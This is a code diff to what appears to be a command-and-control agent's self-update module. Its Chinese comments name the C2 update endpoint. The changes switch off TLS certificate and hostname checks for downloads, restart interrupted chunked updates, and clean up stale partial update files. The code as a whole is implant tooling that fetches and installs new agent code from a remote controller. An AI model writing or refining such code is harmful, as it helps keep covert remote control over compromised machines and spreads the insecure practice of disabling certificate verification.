@@ -86,6 +86,10 @@ def _validate(agent, m):
 
 def _download(url, tmp, size):
     ctx = ssl.create_default_context()
+    # C2 更新端点与传输通道一样常用自签证书；完整性由 manifest HMAC
+    # 与文件 sha256 强校验，不依赖 TLS 证书链。
+    ctx.check_hostname = False
+    ctx.verify_mode = ssl.CERT_NONE
     err = ""
     for attempt in range(4):
         try:
@@ -263,6 +267,11 @@ def handle_update_chunk(agent, body):
         return
     try:
         seq = int(body.get("seq", -1))
+        if seq == 0 and st["seq"] != 0:
+            # 服务端重发/重建下载：丢弃半截数据，从 seq 0 重新开始。
+            st["fh"].seek(0)
+            st["fh"].truncate(0)
+            st["seq"] = 0
         if seq != st["seq"]:
             raise ValueError("seq mismatch")
         data = body.get("data") or b""
@@ -310,6 +319,14 @@ def handle_update(agent, body):
             return
         tmp = os.path.join(os.path.dirname(target), ".yj_upd_%s.part" % uid)
         try:
+            with _INBAND_LOCK:
+                old = _INBAND.pop(uid, None)
+            if old is not None:
+                try:
+                    old["fh"].close()
+                    os.remove(old["tmp"])
+                except Exception:
+                    pass
             fh = open(tmp, "wb")
             with _INBAND_LOCK:
                 _INBAND[uid] = {"m": m, "tmp": tmp, "fh": fh, "seq": 0}
